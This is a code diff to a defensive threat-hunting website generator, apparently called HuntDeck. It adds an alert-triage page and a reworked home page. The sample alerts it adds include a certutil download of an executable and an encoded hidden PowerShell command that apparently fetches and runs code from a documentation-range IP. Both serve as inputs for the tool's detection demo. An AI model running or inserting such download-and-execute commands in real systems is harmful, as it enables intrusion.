@@ -1,3 +1,7 @@
+import { ticket, triage, type Part } from '../triage/assess.ts'
+import { Precedents } from '../triage/precedent.ts'
+import type { Engine } from '../engine/verdict.ts'
+import { triageCard, type Seen } from './triage.ts'
 import { plainTypography } from '../editorial/style.ts'
 import { longDate, plural } from '../editorial/words.ts'
 import { eventsFor, programOf } from '../engine/events.ts'
@@ -13,9 +17,11 @@ import { isTracked, type Behaviour, type Stats } from '../pipeline/ledger.ts'
 import type { ReportRecord } from '../pipeline/store.ts'
 import { markdown, type Page } from './html.ts'
 import { commandRow, hunting, resultCard, ruleRow, type Saved } from './result.ts'
-import { escape, icon, LABEL, MEANING, ORDER, pill, short, type Icon } from './text.ts'
+import { escape, icon, LABEL, MEANING, ORDER, short, type Icon } from './text.ts'
 
 export interface SiteData {
+  parts: Part[]
+  engine: Engine
   /** KQL by Sigma rule ID. */
   queries: Record<string, Query>
   /** Microsoft's own queries that can be tested. */
@@ -96,52 +102,78 @@ const EXAMPLES: [string, string][] = [
   ['Everyday command', 'ping.exe 10.0.0.5'],
 ]
 
+/** One box for one alert, on the home page and on its own page. */
+const desk = (command: string, parent: string): string => `<div class="checker">
+<label class="visually-hidden" for="input">Command line or alert</label>
+<textarea id="input" rows="3" spellcheck="false" autocapitalize="off" autocomplete="off" placeholder="Paste the command line, or the whole alert as text or JSON">${escape(command)}</textarea>
+<label class="parent" for="parent"><span>Started by</span><input id="parent" value="${escape(parent)}" spellcheck="false" autocapitalize="off" autocomplete="off" placeholder="Optional, for example winword.exe"></label>
+<div class="checker-bar"><button id="run" type="button" class="primary">Check</button><span class="meta" id="status" role="status">Runs in your browser. Nothing you paste is sent anywhere.</span></div>
+</div>
+<div class="examples"><span class="meta">Try one:</span>${ALERTS.map(([name, text, started]) => `<button type="button" class="chip" data-example="${escape(text)}"${started ? ` data-parent="${escape(started)}"` : ''}>${name}</button>`).join('')}</div>`
+
+const ALERTS: [name: string, command: string, parent?: string][] = [
+  ['Download with certutil', 'certutil.exe -urlcache -split -f http://203.0.113.9/update.exe C:\\Users\\Public\\update.exe', 'cmd.exe'],
+  ['Hidden PowerShell', 'powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMgAwADMALgAwAC4AMQAxADMALgA5AC8AYQAnACkA'],
+  ['Web server runs whoami', 'cmd.exe /c whoami', 'w3wp.exe'],
+  ['Software install', 'msiexec.exe /i "C:\\Windows\\ccmcache\\1a\\7z2301-x64.msi" /qn /norestart', 'CcmExec.exe'],
+  ['Everyday command', 'ping.exe 10.0.0.5'],
+]
+
+/** The first example, answered at build time, so the page shows a result before anything loads. */
+function sampleCard(data: SiteData): string {
+  const [, command, parent = ''] = ALERTS[0]!
+  const byId = new Map(data.tracked.map(b => [b.id, b]))
+  const library = data.tracked.map(b => ({ id: b.id, kind: b.artifact.kind, platform: b.artifact.platform, text: b.artifact.raw, outcome: b.verdict.outcome, ...(b.artifact.program && { program: b.artifact.program }) }))
+  const result = triage({ kind: 'command', platform: 'windows', raw: command, program: 'certutil.exe' }, { engine: data.engine, precedents: new Precedents(library), parts: data.parts, microsoft: data.microsoft }, parent)
+  const seen = (id: string): Seen | undefined => {
+    const b = byId.get(id)
+    const report = b?.reports[0]
+    return b && report && { id, text: b.artifact.raw, title: plainTypography(report.title), url: report.url, source: report.sourceName, date: b.firstReported, more: b.reports.length - 1 }
+  }
+  const text = ticket(result, id => { const item = seen(id); return item ? [item] : [] }, data.commit, new Date().toISOString().slice(0, 10))
+  return triageCard(result, { root: '{root}', commit: data.commit, seen, note: data.knowledge.program(result.artifact), text })
+}
+
+const promise = 'Paste the command from an alert. See what it does, whether attackers have used it, and what to check next. Then copy the answer into your ticket.'
+
+function triagePage(data: SiteData): Page {
+  const { stats, rules } = data
+  return {
+    path: 'triage/', title: 'Check an alert', script: 'triage.js', description: promise,
+    body: `${heading('Check an alert', promise)}
+${desk('', '')}
+<section id="output" aria-live="polite"></section>
+<section><h2>What you decided before</h2><p>Most alerts come back. Save your answer once and HuntDeck shows it the next time the same program runs the same command. It stays in this browser. To share it, save the file and send it to a colleague.</p><div id="memory"></div></section>
+<section><h2>Where the answer comes from</h2><ul>
+<li><strong>Real attacks.</strong> ${number(stats.behaviours)} commands from ${stats.reports} public reports. "Same command" means that only names, addresses or numbers differ.</li>
+<li><strong>Public rules.</strong> ${number(rules.length)} Sigma rules and the KQL that Microsoft publishes, evaluated against this exact command.</li>
+<li><strong>Notes.</strong> ${data.parts.length} short explanations of command options, kept in <a href="https://github.com/cybrintl/huntdeck/blob/main/knowledge/parts.yml">one public file</a>. A correction is welcome.</li></ul>
+<p>Fixed rules add these up. No AI model sees your command, and the same input always gives the same answer. It never says that a command is safe, because the text alone cannot show that.</p></section>`,
+  }
+}
+
 function home(data: SiteData): Page {
-  const { stats, briefs, tracked, picks, reports, hunts, commit, knowledge, rules } = data
-  const silent = new Map(tracked.filter(b => b.verdict.outcome === 'silent').map(b => [b.id, b]))
-  const open = Object.entries(picks).flatMap(([id, why]) => (silent.has(id) ? [{ b: silent.get(id)!, why }] : []))
-  const [sample] = open
-  const other = stats.outcomes.routine + stats.outcomes.inconclusive
-  const share = (n: number): string => `${Math.round(n / stats.behaviours * 100)}%`
-  const bars: [Outcome, number, string][] = [
-    ['fires', stats.outcomes.fires, 'would raise an alert'], ['weak', stats.outcomes.weak, 'match only a low-priority rule'],
-    ['depends', stats.outcomes.depends, 'depend on missing details'], ['silent', stats.outcomes.silent, 'match nothing at all'],
-  ]
-  const cards: [string, Icon, string, string][] = [
-    ['logs/', 'logs', 'Search my logs for attacks', 'Open a CSV or JSON export. Nothing is uploaded and nothing needs installing.'],
-    ['my-rules/', 'own', 'See what my rules miss', 'Test your own KQL or Sigma rules, or see which public ones to switch on first.'],
-    ['logging/', 'logging', 'Find my blind spots', 'Tick the logs you collect and see which attacks stay invisible.'],
-    ['hunts/', 'hunts', 'Start a hunt', `${Object.keys(hunts).length} step-by-step hunts, each with real commands to search for.`],
-    ['rules/', 'rules', 'Get KQL queries', `Search ${number(rules.length)} public rules. ${number(Object.keys(data.queries).length)} come as tested KQL for Microsoft Defender.`],
-    ['behaviors/', 'library', 'Browse real attacks', `${number(stats.behaviours)} commands that attackers ran, taken from ${stats.reports} reports.`],
-    ['programs/', 'tools', 'Look up a tool', 'What certutil, rundll32 or PsExec is for, and how attackers use it.'],
-    ['coverage/', 'coverage', 'See the ATT&CK map', 'Which techniques public rules watch, and which have none.'],
-    ['toolbox/', 'toolbox', 'Decode something', 'Unwrap an encoded command, pull out indicators or convert a timestamp.'],
+  const { stats, briefs, reports, hunts, rules, queries } = data
+  const roles: [title: string, text: string, links: [href: string, text: string][]][] = [
+    ['I answer alerts', 'Decide faster, and leave a note that others can follow.', [['triage/', 'Check an alert'], ['connect/', 'Right-click in your SIEM'], ['logs/', 'Check a log export'], ['toolbox/', 'Decode text']]],
+    ['I hunt', 'Look for what no rule reports.', [['hunts/', `${Object.keys(hunts).length} ready-made hunts`], ['behaviors/?outcome=silent', `${stats.outcomes.silent} attacks that public rules miss`], ['programs/', 'How attackers use a tool'], ['list/', 'My hunt list']]],
+    ['I write detections', 'Find the holes, then fill them.', [['my-rules/', 'Test my KQL or Sigma'], ['check/', 'Would a rule catch this?'], ['rules/', `${number(Object.keys(queries).length)} rules as tested KQL`], ['logging/', 'What my logs cannot show']]],
   ]
   return {
-    path: '', title: 'HuntDeck', script: 'check.js',
-    description: `Paste a command from a threat report and see which of ${number(rules.length)} public detection rules would catch it, which would miss it, and how to hunt for it.`,
-    body: `<section class="hero"><h1>Would anyone notice this attack?</h1>
-<p class="lede">Paste a command an attacker used and see whether any of ${number(rules.length)} public Sigma rules, or Microsoft's own KQL, would catch it. Then try your own logs and rules. Free, no account, and nothing leaves your browser.</p>
-${modes('check/')}
-${checker(4, sample ? sample.b.artifact.raw : EXAMPLES[1]![1])}</section>
-<section id="output" aria-live="polite">${sample ? resultCard(sample.b.artifact, sample.b.verdict, { commit, note: knowledge.program(sample.b.artifact), telemetry: knowledge.telemetry(sample.b.artifact), href: `{root}behaviors/${sample.b.id}/`, id: sample.b.id, microsoft: publishedFor(sample.b.artifact, data.microsoft) }) : ''}</section>
+    path: '', title: 'HuntDeck', script: 'triage.js', description: promise,
+    body: `<section class="hero"><h1>Is this command an attack?</h1>
+<p class="lede">${promise} Free, no account, and nothing leaves your browser.</p>
+${desk(ALERTS[0]![1], ALERTS[0]![2]!)}</section>
+<section id="output" aria-live="polite">${sampleCard(data)}</section>
 
-<section><h2>How it works</h2><ol class="steps">
-<li><strong>Attackers get written up.</strong> Security companies publish what they saw during real break-ins, including the exact commands. HuntDeck reads new reports every day.</li>
-<li><strong>Each command is tested.</strong> HuntDeck runs it against the logic of public Sigma rules, which many security teams use, and against Microsoft's own published KQL.</li>
-<li><strong>You see the holes.</strong> If no rule matches, someone has to go and look for it. That is threat hunting.</li>
-</ol></section>
+<section class="card strip"><div><h2>Use it where you work</h2><p>Select a command in Defender, Sentinel, Splunk or Elastic, right-click and choose "Check with HuntDeck". The browser extension is a few lines of code and cannot read your pages.</p></div><a class="button" href="{root}connect/">Set it up</a></section>
 
-<section><h2>What public Sigma rules catch today</h2>
-<p>${number(stats.behaviours)} real attacker commands from ${stats.reports} reports. Choose a group to see them.</p>
-<div class="stats">${bars.map(([o, n, text]) => `<a class="stat v-${o}" href="{root}behaviors/?outcome=${o}">${pill(o)}<b>${number(n)}</b><span>${text}</span><em>${share(n)}</em></a>`).join('')}</div>
-<p class="meta">The other ${other} are everyday commands, or were cut short in the report.</p></section>
+<section><h2>What do you do?</h2><div class="cards">${roles.map(([title, text, links]) => `<div class="card role"><h3>${title}</h3><p>${text}</p><ul>${links.map(([href, name]) => `<li><a href="{root}${href}">${name}${icon('arrow')}</a></li>`).join('')}</ul></div>`).join('')}</div></section>
 
-<section><h2>What do you want to do?</h2><div class="cards">${cards.map(([href, name, title, text]) => `<a class="card go" href="{root}${href}">${icon(name)}<strong>${title}</strong><span>${text}</span></a>`).join('')}</div></section>
-
-<section><h2>Real attacks that no public Sigma rule catches</h2>${commandList(open.slice(0, 6).map(item => item.b), b => picks[b.id]!)}
-<p><a class="more-link" href="{root}behaviors/?outcome=silent">See all ${stats.outcomes.silent} missed commands${icon('arrow')}</a></p></section>
+<section><h2>What it knows</h2><div class="stats">${([
+  [stats.behaviours, 'commands that attackers ran', 'behaviors/'], [stats.reports, 'public threat reports, read daily', 'reports/'],
+  [rules.length, 'public Sigma rules', 'rules/'], [stats.outcomes.silent, 'attacker commands that none of them match', 'behaviors/?outcome=silent'],
+] as [number, string, string][]).map(([n, text, href]) => `<a class="stat" href="{root}${href}"><b>${number(n)}</b><span>${text}</span></a>`).join('')}</div></section>
 
 <section class="two"><div><h2>Latest brief</h2>${briefCards(briefs.slice(0, 3))}</div><div><h2>New reports</h2>${reportRows([...reports].sort((a, b) => b.published.localeCompare(a.published)).slice(0, 4), data)}</div></section>`,
   }
@@ -496,7 +528,7 @@ export function allPages(data: SiteData, texts: Record<string, string>): Page[] 
   const { briefs, tracked, reports } = data
   const article = (source: string): string => `<div class="article">${markdown(source)}</div>`
   return [
-    home(data), ...toolPages(data), ...huntPages(data), ...programPages(data), ...coveragePages(data),
+    home(data), triagePage(data), ...toolPages(data), ...huntPages(data), ...programPages(data), ...coveragePages(data),
     {
       path: 'briefs/', title: 'Daily briefs', description: 'Daily threat hunting briefs built from public reporting.',
       body: `${heading('Daily briefs', 'One recent report, what public rules catch in it and what they miss. Also available by <a href="{root}feed.xml">RSS</a>.')}${briefCards(briefs)}`,
@@ -509,6 +541,7 @@ export function allPages(data: SiteData, texts: Record<string, string>): Page[] 
     ...reports.map(report => reportPage(report, data)),
     { path: 'guide/', title: 'Guide', description: 'What HuntDeck does and how to use it, in plain words.', body: article(texts.guide!) },
     { path: 'method/', title: 'How it works', description: 'How HuntDeck turns a threat report into results against public Sigma rules.', body: article(texts.method!) },
+    { path: 'connect/', title: 'Add HuntDeck to your SIEM', description: 'Check a command with a right-click in Defender, Sentinel, Splunk or Elastic.', body: article(texts.connect!) },
     { path: 'compare/', title: 'How it compares', description: 'When to use HuntDeck, and when another tool is the better choice.', body: article(texts.compare!) },
     { path: 'about/', title: 'About', description: 'What HuntDeck is, what it is not, and who it depends on.', body: article(texts.about!) },
     { path: '404.html', title: 'Not found', description: 'This page does not exist.', body: '<h1>Page not found</h1><p class="lede">This address does not exist. <a href="{root}">Go to the home page</a>.</p>' },
